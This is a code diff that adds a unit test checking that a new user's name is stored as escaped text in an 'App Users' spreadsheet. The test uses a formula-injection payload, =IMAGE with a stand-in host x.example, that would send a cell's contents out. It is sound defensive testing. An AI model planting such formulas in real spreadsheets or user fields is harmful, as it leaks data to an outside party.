@@ -154,3 +154,10 @@ test("an unapproved person can't download", () => {
   eq(ctx.handleRequest(EXPORT, env({ usersRows: [], sendExport, rateLimit: () => true })).response.status, "not_approved");
   eq(sendExport.calls.length, 0);
 });
+
+test("a new person's name can't become a formula in App Users", () => {
+  const evil = makeInitData(TOKEN, userFields({ id: 222, first_name: '=IMAGE("https://x.example/?"&B2)', username: "@x" }));
+  const r = ctx.handleRequest({ initData: evil }, env({ usersRows: [] }));
+  eq(r.response.name, '=IMAGE("https://x.example/?"&B2)');
+  eq([r.userWrite.row[1], r.userWrite.row[2]], ["'=IMAGE(\"https://x.example/?\"&B2)", "'@x"]);
+});
